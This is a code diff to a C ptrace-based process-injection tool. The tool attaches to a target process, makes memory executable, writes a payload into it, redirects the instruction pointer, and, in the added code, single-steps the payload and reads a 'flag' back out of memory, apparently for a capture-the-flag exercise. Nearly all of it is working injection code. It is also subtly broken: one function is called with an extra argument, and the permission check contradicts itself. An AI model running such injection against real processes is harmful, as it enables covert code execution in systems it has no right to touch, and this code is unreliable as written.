@@ -1,5 +1,7 @@
+#define _GNU_SOURCE
 #include <errno.h>
 #include <limits.h>
+#include <signal.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
@@ -160,6 +162,64 @@ int remoteMprotect(pid_t pid, unsigned long address, size_t size, int protection
 
   return 0;
 }
+int validateMemoryPermissions(pid_t pid, unsigned long address, size_t size)
+{
+  char maps_path[256];
+  FILE *maps_file;
+  char line[512];
+  unsigned long start, end;
+  char perms[5];
+  int has_read = 0, has_write = 0, has_exec = 0;
+
+  snprintf(maps_path, sizeof(maps_path), "/proc/%d/maps", pid);
+  maps_file = fopen(maps_path, "r");
+  if (!maps_file) {
+    perror("Failed to open /proc/pid/maps");
+    return 1;
+  }
+
+  printf("\n📋 VALIDATING MEMORY PERMISSIONS:\n");
+  printf("   Target address: 0x%016lx\n", address);
+  printf("   Size: %zu bytes\n", size);
+  printf("   Expected: r-xp (READ | EXEC)\n\n");
+
+  while (fgets(line, sizeof(line), maps_file)) {
+    if (sscanf(line, "%lx-%lx %s", &start, &end, perms) == 3) {
+      if (address >= start && address < end) {
+        printf("   ✓ Found in maps:\n");
+        printf("     Address range: 0x%lx - 0x%lx\n", start, end);
+        printf("     Permissions: %s\n", perms);
+
+        has_read = (perms[0] == 'r');
+        has_write = (perms[1] == 'w');
+        has_exec = (perms[2] == 'x');
+
+        printf("     Read:  %s ✓\n", has_read ? "YES" : "NO ❌");
+        printf("     Write: %s ✓\n", has_write ? "YES" : "NO ❌");
+        printf("     Exec:  %s %s\n", has_exec ? "YES" : "NO", has_exec ? "✓" : "❌");
+
+        fclose(maps_file);
+
+        if (!has_exec) {
+          printf("\n   ❌ CRITICAL: Memory is NOT executable!\n");
+          printf("   This is why the payload is crashing!\n\n");
+          return 1;
+        }
+
+        if (!has_read || !has_write) {
+          printf("\n   ⚠️  WARNING: Missing read or write permissions!\n\n");
+        }
+
+        printf("   ✓ All required permissions are set!\n\n");
+        return 0;
+      }
+    }
+  }
+
+  fclose(maps_file);
+  printf("   ❌ Address 0x%lx not found in /proc/%d/maps!\n", address, pid);
+  return 1;
+}
 
 int processContinue(pid_t pid)
 {
@@ -168,6 +228,82 @@ int processContinue(pid_t pid)
     perror("ptrace CONT failed");
     return 1;
   }
+  return 0;
+}
+
+int singleStepPayload(pid_t pid, int max_steps)
+{
+  int status;
+  struct user_regs_struct regs;
+
+  printf("\n🔍 SINGLE-STEPPING THROUGH PAYLOAD (%d instructions max):\n", max_steps);
+  printf("╔════════════════════════════════════════════════════════════════╗\n");
+
+  for (int step = 0; step < max_steps; step++) {
+    if (ptrace(PTRACE_SINGLESTEP, pid, NULL, NULL) == -1) {
+      perror("ptrace SINGLESTEP failed");
+      return 1;
+    }
+
+    if (waitpid(pid, &status, 0) == -1) {
+      perror("waitpid failed");
+      return 1;
+    }
+
+    if (getRegisters(pid, &regs) != 0) {
+      printf("Failed to get registers\n");
+      return 1;
+    }
+
+    printf("║ Step %3d │ RIP: 0x%016lx │ RAX: 0x%016lx │ RSP: 0x%016lx ║\n",
+           step, regs.rip, regs.rax, regs.rsp);
+
+    if (WIFEXITED(status)) {
+      printf("║ ✓ Process exited with code: %d\n", WEXITSTATUS(status));
+      printf("╚════════════════════════════════════════════════════════════════╝\n");
+      return 0;
+    }
+
+    if (WIFSIGNALED(status)) {
+      int sig = WTERMSIG(status);
+      printf("║ ❌ Process terminated by signal: %d at step %d\n", sig, step);
+      printf("╚════════════════════════════════════════════════════════════════╝\n");
+      return 1;
+    }
+
+    if (WIFSTOPPED(status)) {
+      int sig = WSTOPSIG(status);
+      if (sig != SIGTRAP) {
+        printf("║ ❌ Process stopped by signal: %d at step %d\n", sig, step);
+        printf("╚════════════════════════════════════════════════════════════════╝\n");
+        return 1;
+      }
+    }
+  }
+
+  printf("║ ... (max steps reached)\n");
+  printf("╚════════════════════════════════════════════════════════════════╝\n");
+  return 0;
+}
+
+int waitForProcessStop(pid_t pid)
+{
+  int status;
+  pid_t result = waitpid(pid, &status, 0);
+
+  if (result == -1) {
+    perror("waitpid failed");
+    return 1;
+  }
+
+  if (WIFEXITED(status)) {
+    printf("Process %d exited with code: %d\n", pid, WEXITSTATUS(status));
+  } else if (WIFSIGNALED(status)) {
+    printf("Process %d terminated by signal: %d\n", pid, WTERMSIG(status));
+  } else if (WIFSTOPPED(status)) {
+    printf("Process %d stopped by signal: %d\n", pid, WSTOPSIG(status));
+  }
+
   return 0;
 }
 
@@ -206,11 +342,147 @@ int writePayloadToProcess(pid_t pid, const unsigned char *payload,
   return 0;
 }
 
+int readRemoteMemory(pid_t pid, unsigned long addr, unsigned char *buffer, size_t size)
+{
+  size_t bytes_read = 0;
+  while (bytes_read < size) {
+    long word = ptrace(PTRACE_PEEKTEXT, pid, addr + bytes_read, NULL);
+    if (word == -1 && errno != 0) {
+      perror("ptrace PEEKTEXT failed");
+      return 1;
+    }
+
+    size_t remaining = size - bytes_read;
+    size_t to_copy = remaining < sizeof(word) ? remaining : sizeof(word);
+    memcpy(buffer + bytes_read, &word, to_copy);
+    bytes_read += to_copy;
+  }
+  return 0;
+}
+
 void logProcessInfo(pid_t pid, unsigned long address, size_t payload_size)
 {
-  printf("Target PID: %d\n", pid);
-  printf("Payload address: 0x%lx\n", address);
-  printf("Payload size: %zu bytes\n", payload_size);
+  unsigned char *remote_buffer = malloc(payload_size);
+  if (!remote_buffer) {
+    fprintf(stderr, "Failed to allocate buffer for remote memory\n");
+    return;
+  }
+
+  if (readRemoteMemory(pid, address, remote_buffer, payload_size) != 0) {
+    fprintf(stderr, "Failed to read remote memory\n");
+    free(remote_buffer);
+    return;
+  }
+
+  printf("\n╔════════════════════════════════════════════════════════════════╗\n");
+  printf("║                      PROCESS INJECTION INFO                    ║\n");
+  printf("╠════════════════════════════════════════════════════════════════╣\n");
+  printf("║ Target PID:        %-45d ║\n", pid);
+  printf("║ Payload Address:   0x%-44lx ║\n", address);
+  printf("║ Payload Size:      %-45zu bytes ║\n", payload_size);
+  printf("╠════════════════════════════════════════════════════════════════╣\n");
+  printf("║                         MEMORY DUMP                            ║\n");
+  printf("╠════════════════════════════════════════════════════════════════╣\n");
+
+  const size_t BYTES_PER_ROW = 16;
+
+  for (size_t i = 0; i < payload_size; i += BYTES_PER_ROW) {
+    printf("║ 0x%016lx │ ", address + i);
+
+    for (size_t j = 0; j < BYTES_PER_ROW; j++) {
+      if (i + j < payload_size) {
+        printf("%02x ", remote_buffer[i + j]);
+      } else {
+        printf("   ");
+      }
+      if (j == 7) printf("  ");
+    }
+
+    printf("│ ");
+
+    for (size_t j = 0; j < BYTES_PER_ROW; j++) {
+      if (i + j < payload_size) {
+        unsigned char c = remote_buffer[i + j];
+        if (c >= 32 && c < 127) {
+          printf("%c", c);
+        } else {
+          printf(".");
+        }
+      }
+    }
+    printf(" ║\n");
+  }
+
+  printf("╚════════════════════════════════════════════════════════════════╝\n\n");
+  free(remote_buffer);
+}
+
+void printAllRegisters(struct user_regs_struct *regs)
+{
+  printf("\n╔════════════════════════════════════════════════════════════════╗\n");
+  printf("║                      PROCESS REGISTERS                         ║\n");
+  printf("╠════════════════════════════════════════════════════════════════╣\n");
+  printf("║ RAX: 0x%016lx  │  RBX: 0x%016lx ║\n", regs->rax, regs->rbx);
+  printf("║ RCX: 0x%016lx  │  RDX: 0x%016lx ║\n", regs->rcx, regs->rdx);
+  printf("║ RSI: 0x%016lx  │  RDI: 0x%016lx ║\n", regs->rsi, regs->rdi);
+  printf("║ RBP: 0x%016lx  │  RSP: 0x%016lx ║\n", regs->rbp, regs->rsp);
+  printf("║ R8:  0x%016lx  │  R9:  0x%016lx ║\n", regs->r8, regs->r9);
+  printf("║ R10: 0x%016lx  │  R11: 0x%016lx ║\n", regs->r10, regs->r11);
+  printf("║ R12: 0x%016lx  │  R13: 0x%016lx ║\n", regs->r12, regs->r13);
+  printf("║ R14: 0x%016lx  │  R15: 0x%016lx ║\n", regs->r14, regs->r15);
+  printf("║ RIP: 0x%016lx  │ RFLAGS: 0x%016lx ║\n", regs->rip, regs->eflags);
+  printf("║ CS:  0x%04llx              │  SS:  0x%04llx             ║\n", regs->cs, regs->ss);
+  printf("╚════════════════════════════════════════════════════════════════╝\n\n");
+}
+
+void printRemoteStack(pid_t pid, unsigned long rsp, size_t num_bytes)
+{
+  unsigned char *stack_data = malloc(num_bytes);
+  if (!stack_data) {
+    fprintf(stderr, "Failed to allocate buffer for stack\n");
+    return;
+  }
+
+  if (readRemoteMemory(pid, rsp, stack_data, num_bytes) != 0) {
+    fprintf(stderr, "Failed to read remote stack\n");
+    free(stack_data);
+    return;
+  }
+
+  printf("\n╔════════════════════════════════════════════════════════════════╗\n");
+  printf("║                    PROCESS STACK (RSP AREA)                    ║\n");
+  printf("╠════════════════════════════════════════════════════════════════╣\n");
+
+  const size_t BYTES_PER_ROW = 16;
+  for (size_t i = 0; i < num_bytes; i += BYTES_PER_ROW) {
+    printf("║ 0x%016lx │ ", rsp + i);
+
+    for (size_t j = 0; j < BYTES_PER_ROW; j++) {
+      if (i + j < num_bytes) {
+        printf("%02x ", stack_data[i + j]);
+      } else {
+        printf("   ");
+      }
+      if (j == 7) printf("  ");
+    }
+
+    printf("│ ");
+
+    for (size_t j = 0; j < BYTES_PER_ROW; j++) {
+      if (i + j < num_bytes) {
+        unsigned char c = stack_data[i + j];
+        if (c >= 32 && c < 127) {
+          printf("%c", c);
+        } else {
+          printf(".");
+        }
+      }
+    }
+    printf(" ║\n");
+  }
+
+  printf("╚════════════════════════════════════════════════════════════════╝\n\n");
+  free(stack_data);
 }
 
 int detachFromProcess(pid_t pid)
@@ -308,7 +580,14 @@ int main(int argc, char **argv)
   }
   printf("Set memory protection to PROT_READ | PROT_WRITE | PROT_EXEC\n");
 
-  logProcessInfo(pid, address, payload_size);
+  if (validateMemoryPermissions(pid, address, payload_size) != 0) {
+    fprintf(stderr, "Memory permissions validation FAILED!\n");
+    detachFromProcess(pid);
+    free(payload);
+    return 1;
+  }
+
+  logProcessInfo(pid, address, payload_size, payload);
 
   if (writePayloadToProcess(pid, payload, payload_size, address) != 0) {
     fprintf(stderr, "Failed to write payload\n");
@@ -329,18 +608,66 @@ int main(int argc, char **argv)
   }
   printf("Set instruction pointer to payload address\n");
 
-  if (processContinue(pid) != 0) {
-    fprintf(stderr, "Failed to continue process\n");
+  struct user_regs_struct verify_regs;
+  if (getRegisters(pid, &verify_regs) != 0) {
+    fprintf(stderr, "Failed to verify registers\n");
     return 1;
   }
-  printf("Process continued, payload should be executing\n");
+
+  printf("\n⚠️  VERIFYING REGISTERS IN REMOTE PROCESS:\n");
+  printf("   Expected RIP: 0x%016lx\n", address);
+  printf("   Actual RIP:   0x%016lx\n", verify_regs.rip);
+  if (verify_regs.rip != address) {
+    printf("   ❌ RIP MISMATCH! Register was NOT set correctly!\n\n");
+  } else {
+    printf("   ✓ RIP correctly set\n\n");
+  }
+
+  printAllRegisters(&verify_regs);
+  printRemoteStack(pid, verify_regs.rsp, 256);
+
+  if (singleStepPayload(pid, 100) != 0) {
+    fprintf(stderr, "Payload execution failed or completed\n");
+  }
+
+  printf("\n📖 ATTEMPTING TO READ FLAG FROM REMOTE MEMORY:\n");
+  printf("   Allocated address: 0x%lx\n", address);
+  printf("   Payload size: %zu bytes\n", payload_size);
+  printf("   Reading from offset: 0x%lx (after payload)\n\n", address + 512);
+
+  unsigned char flag_buffer[4096];
+  memset(flag_buffer, 0, sizeof(flag_buffer));
+
+  if (readRemoteMemory(pid, address + 512, flag_buffer, 2048) == 0) {
+    printf("╔════════════════════════════════════════════════════════════════╗\n");
+    printf("║                         🚩 FLAG OUTPUT                         ║\n");
+    printf("╠════════════════════════════════════════════════════════════════╣\n");
+
+    size_t len = 0;
+    for (size_t i = 0; i < 2048 && flag_buffer[i] != 0; i++) {
+      len++;
+    }
+
+    if (len > 0) {
+      printf("║ %s\n", flag_buffer);
+      printf("╠════════════════════════════════════════════════════════════════╣\n");
+      printf("║ Length: %zu bytes\n", len);
+    } else {
+      printf("║ (No flag data found at this location)\n");
+      printf("║ Try modifying shellcode to write flag to memory location:\n");
+      printf("║ write(fd, buffer, length) instead of writing to stdout\n");
+    }
+    printf("╚════════════════════════════════════════════════════════════════╝\n");
+  } else {
+    printf("   ⚠️  Could not read remote memory\n");
+  }
 
   if (detachFromProcess(pid) != 0) {
     fprintf(stderr, "Failed to detach from process\n");
     return 1;
   }
-  printf("Detached from process %d\n", pid);
- 
+  printf("\nDetached from process %d\n", pid);
+
   printf("Injection complete for PID %d\n", pid);
   free(payload);
 
